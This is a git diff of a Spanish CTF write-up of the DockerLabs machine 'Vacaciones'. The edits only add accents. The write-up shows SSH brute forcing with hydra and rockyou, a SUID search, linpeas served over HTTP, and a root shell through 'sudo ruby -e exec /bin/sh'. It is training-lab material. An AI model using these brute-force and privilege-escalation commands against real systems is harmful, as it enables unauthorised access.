@@ -3,7 +3,7 @@ title: "Vacaciones"
 description: "Fuerza bruta contra SSH y escalada de privilegios con sudo en una máquina muy fácil."
 date: 2026-09-29 12:00:00 +0100
 categories: [Writeups, DockerLabs]
-tags: [dockerlabs, muy-facil, fuerza-bruta, ssh, sudo]
+tags: [dockerlabs, muy-fácil, fuerza-bruta, ssh, sudo]
 image:
   path: /assets/img/portadas/vacaciones.png
   alt: "Portada del writeup de Vacaciones"
@@ -12,15 +12,15 @@ render_with_liquid: false
 
 ## Resumen
 
-Es una maquina de dificultad muy facil en la que se trabaja el uso de la fuerza bruta a un servidor ssh y la escalada de privilegios.
+Es una máquina de dificultad muy fácil en la que se trabaja el uso de la fuerza bruta a un servidor ssh y la escalada de privilegios.
 
 
-## Enumeracion
+## Enumeración
 
-Empiezo haciendo un ping a la maquina para ver el TTL y asi hacerme una idea de que sistema operativo esta usando.
+Empiezo haciendo un ping a la máquina para ver el TTL y así hacerme una idea de que sistema operativo está usando.
 `ping -c 1 vmip`
 
-Sigo enumerando con nmap para ver que puertos tiene abiertos.
+Sigo enumerando con nmap para ver qué puertos tiene abiertos.
 `nmap -sVC vmip`
 ```
 PORT   STATE SERVICE VERSION
@@ -37,9 +37,9 @@ Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 
 ```
 
-## Analisis puerto 80
+## Análisis puerto 80
 
-Empiezo haciendo un curl a la web para ver que devuelve.
+Empiezo haciendo un curl a la web para ver qué devuelve.
 `curl vmip`
 `<!-- De : Juan Para: Camilo , te he dejado un correo es importante... -->`
 
@@ -48,7 +48,7 @@ Devuelve un comentario, en principio con esto no se puede hacer mucho pero como 
 ## Fuerza bruta al puerto 22
 
 Ya que el mensaje es de Juan para Camilo diciendo que tiene algo importante.
-Asi que empiezo haciendo fuerza bruta al usuario camilo.
+Así que empiezo haciendo fuerza bruta al usuario camilo.
 
 `hydra -l camilo -P /usr/share/wordlists/rockyou.txt ssh://172.17.0.2`
 ```
@@ -72,7 +72,7 @@ Sorry, user camilo may not run sudo on 0547a2728bb4.
 $ 
 ```
 
-Veo que no puedo asi que miro que archivos hay con SUID.
+Veo que no puedo así que miro qué archivos hay con SUID.
 `find / -perm -4000 -type f 2>/dev/null`
 ```
 /usr/bin/passwd
@@ -88,9 +88,9 @@ Veo que no puedo asi que miro que archivos hay con SUID.
 /bin/mount
 ```
 
-Son los SUID estandar asi que mi siguiente paso es ejecutar linpeas.
+Son los SUID estándar así que mi siguiente paso es ejecutar linpeas.
 
-En la maquina atacante:
+En la máquina atacante:
 
 ```
 python3 -m http.server 8000     
@@ -108,7 +108,7 @@ Y al terminar el escaneo nos encuentra esto:
 
 `425278      4 -rw-r--r--   1 root     mail          144 Apr 25  2024 /var/mail/camilo/correo.txt`
 
-Dice que hay un correo como indicaba el comentario de la web asi que me dispongo a leerlo.
+Dice que hay un correo como indicaba el comentario de la web así que me dispongo a leerlo.
 
 `Me voy de vacaciones y no he terminado el trabajo que me dio el jefe. Por si acaso lo pide, aquí tienes la contraseña: 2k****`
 
@@ -118,7 +118,7 @@ Ya teniendo la contraseña de Juan tocara entrar al usuario Juan.
 
 `su juan`
 
-Ya con el usuario juan vuelvo a probar `sudo -l` para ver que puede ejecutar con sudo.
+Ya con el usuario juan vuelvo a probar `sudo -l` para ver qué puede ejecutar con sudo.
 
 ```
 $ sudo -l
@@ -130,14 +130,14 @@ User juan may run the following commands on 3fa9ed8f887d:
 
 ```
 
-Aqui veo ya algo interesante que es que podemos ejecutar ruby como cualquier usuario sin necesidad de contraseña. 
+Aquí veo ya algo interesante que es que podemos ejecutar ruby como cualquier usuario sin necesidad de contraseña. 
 
 Esto podemos usarlo a nuestro favor para conseguir una shell como root.
 ````
 sudo ruby -e 'exec "/bin/sh"'
 ````
 
-Con este comando lo que hacemos es pasarle un codigo como string y luego reemplaza el proceso actual por lo que le decimos en el comando que  en este caso es una shell.
+Con este comando lo que hacemos es pasarle un código como string y luego reemplaza el proceso actual por lo que le decimos en el comando que  en este caso es una shell.
 
 ### Root
 
